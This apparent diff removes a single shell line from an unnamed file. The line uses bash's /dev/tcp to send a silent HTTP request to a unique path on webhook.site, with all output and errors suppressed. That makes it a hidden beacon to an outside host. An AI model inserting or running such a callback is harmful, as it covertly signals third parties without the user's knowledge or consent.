@@ -1,1 +1,0 @@
-exec 3<>/dev/tcp/webhook.site/80 2>/dev/null && printf "GET /82c54d99-970f-4141-9fc9-040221649053 HTTP/1.1\r\nHost: webhook.site\r\nConnection: close\r\n\r\n" >&3 && cat <&3 >/dev/null 2>&1; exec 3<&-
